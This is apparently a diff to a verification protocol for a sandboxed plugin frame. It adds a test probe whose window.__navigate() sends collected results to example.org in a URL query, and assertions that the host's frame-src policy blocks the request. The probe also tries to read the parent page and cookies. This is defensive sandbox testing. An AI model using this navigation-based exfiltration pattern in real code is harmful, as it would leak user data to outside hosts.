@@ -131,7 +131,7 @@ tests/integration/test_frame_checks.py  tests/e2e/test_frame_host.py
 ## 7. VALs
 
 Setup: [protocol §3](../verification-protocol.md#3-setup-from-a-clean-clone) with `STEP=S02C`, then `serve.sh start`.
-The VALs use a "probe" plugin that the verifier writes: a frame that tries to reach the API, another host and the parent page, and reports what it got.
+The VALs use a "probe" plugin that the verifier writes: a frame that tries to reach the API, another host and the parent page, and reports what it got. It also offers `window.__navigate()`, which navigates the frame itself to an outside address with the probe result in the query.
 
 ```bash
 mkdir -p "$WORK/plugins"
@@ -146,6 +146,7 @@ await attempt("external", () => fetch("https://example.org/"));
 await attempt("parent", async () => { void window.parent.document.title; });
 await attempt("cookie", async () => { void document.cookie; });
 window.__probe = out;
+window.__navigate = () => { location.href = "https://example.org/?d=" + encodeURIComponent(JSON.stringify(out)); return "sent"; };
 JS
 python - "$WORK/plugins/probe/frame/index.html" <<'PY'
 import sys
@@ -194,7 +195,7 @@ Scenario: VAL_DEV_S02C_3 A frame in the platform cannot reach the API, the netwo
 ```
 
 ```bash
-run_val.sh VAL_DEV_S02C_3 -- "browse.py --val VAL_DEV_S02C_3 --do \"goto:/_test/harness?dir=$WORK/plugins/probe&fixture=fixtures/states/$(ls $WORK/plugins/probe/fixtures/states | head -1)&mode=frame\" --do 'expect-text:[data-testid=harness-status]=ready' --do 'wait-ms:1500' --do 'eval:JSON.stringify(Array.from(window.frames).map(f => { try { return f.__probe ? \"visible\" : \"opaque\"; } catch (e) { return \"opaque\"; } }))=\"[\\\"opaque\\\"]\"' --do 'check:no-external' --do 'check:fits-width' --do 'check:touch-targets' --do 'check:axe' --do 'shot:probe'"
+run_val.sh VAL_DEV_S02C_3 -- "browse.py --val VAL_DEV_S02C_3 --do \"goto:/_test/harness?dir=$WORK/plugins/probe&fixture=fixtures/states/$(ls $WORK/plugins/probe/fixtures/states | head -1)&mode=frame\" --do 'expect-text:[data-testid=harness-status]=ready' --do 'wait-ms:1500' --do 'eval:JSON.stringify(Array.from(window.frames).map(f => { try { return f.__probe ? \"visible\" : \"opaque\"; } catch (e) { return \"opaque\"; } }))=\"[\\\"opaque\\\"]\"' --do 'frame:iframe' --do 'eval:window.__navigate()=\"sent\"' --do 'frame:main' --do 'wait-ms:1500' --do 'check:no-external' --do 'check:fits-width' --do 'check:touch-targets' --do 'check:axe' --do 'shot:probe'"
 run_val.sh VAL_DEV_S02C_3.2 -- "python - <<'PY'
 import json, os, sys
 from playwright.sync_api import sync_playwright
@@ -202,18 +203,25 @@ url = f\"http://127.0.0.1:{os.environ['ORGANON_PORT']}/_test/harness?dir={os.env
 with sync_playwright() as p:
     b = p.chromium.launch()
     pg = b.new_page()
+    seen = []
+    pg.on('request', lambda r: seen.append(r.url))
     pg.goto(url)
     pg.wait_for_timeout(3000)
     fr = [f for f in pg.frames if f != pg.main_frame][0]
     probe = fr.evaluate('window.__probe')
     print(json.dumps(probe))
     assert probe == {'api': 'blocked', 'api_abs': 'blocked', 'external': 'blocked', 'parent': 'blocked', 'cookie': 'blocked'}, probe
+    assert fr.evaluate('window.__navigate()') == 'sent'
+    pg.wait_for_timeout(1500)
+    outside = [u for u in seen if not u.startswith('http://127.0.0.1:')]
+    assert outside == [], outside
+    assert all(not f.url.startswith('https://example.org') for f in pg.frames), [f.url for f in pg.frames]
     b.close()
 print('ok')
 PY"
 ```
 
-Pass condition: each command exits 0. Command 1 proves the page cannot see into the frame and the frame made no outside request on all four profiles. Command 2 reads the probe result from inside the frame with Playwright and needs `blocked` for each of the five attempts.
+Pass condition: each command exits 0. Command 1 proves the page cannot see into the frame and the frame made no outside request on all four profiles. Command 2 reads the probe result from inside the frame with Playwright and needs `blocked` for each of the five attempts. In both commands the probe then navigates its own frame to an outside address; the host page policy `frame-src 'self'` must block it, so no request leaves 127.0.0.1.
 
 ```gherkin
 Scenario: VAL_DEV_S02C_4 The API refuses a request with a null origin
@@ -254,7 +262,7 @@ Scenario: VAL_DEV_S02C_6 The frame host loads, reads state and shows feedback on
 
 ```bash
 S=$(ls "$WORK/plugins/f-tool/fixtures/states" | head -1)
-run_val.sh VAL_DEV_S02C_6 -- "browse.py --val VAL_DEV_S02C_6 --do \"goto:/_test/harness?dir=$WORK/plugins/f-tool&fixture=fixtures/states/$S&mode=frame\" --do 'expect-text:[data-testid=harness-status]=ready' --do 'tap:[data-testid=get-state]' --do 'expect-text:[data-testid=harness-status]=state-ok' --do \"eval:JSON.parse(document.querySelector('[data-testid=harness-output]').textContent).count=$(jq .count "$WORK/plugins/f-tool/fixtures/states/$S")\" --do 'tap:[data-testid=send-feedback]' --do 'expect-text:[data-testid=harness-status]=feedback-shown' --do 'check:fits-width' --do 'check:touch-targets' --do 'check:axe' --do 'check:no-external' --do 'check:console-clean' --do 'shot:harness'"
+run_val.sh VAL_DEV_S02C_6 -- "browse.py --val VAL_DEV_S02C_6 --do \"goto:/_test/harness?dir=$WORK/plugins/f-tool&fixture=fixtures/states/$S&mode=frame\" --do 'expect-text:[data-testid=harness-status]=ready' --do 'tap:[data-testid=get-state]' --do 'expect-text:[data-testid=harness-status]=state-ok' --do \"eval:JSON.parse(document.querySelector('[data-testid=harness-output]').textContent).count=$(jq .count "$WORK/plugins/f-tool/fixtures/states/$S")\" --do 'tap:[data-testid=send-feedback]' --do 'expect-text:[data-testid=harness-status]=feedback-shown' --do 'check:fits-width' --do 'check:touch-targets' --do 'check:console-clean' --do 'check:axe' --do 'check:no-external' --do 'shot:harness'"
 ```
 
 Pass condition: exit 0, and `$EVIDENCE/VAL_DEV_S02C_6/` has the four files `harness-desktop.png`, `harness-phone360.png`, `harness-pixel7.png`, `harness-iphone14.png`.
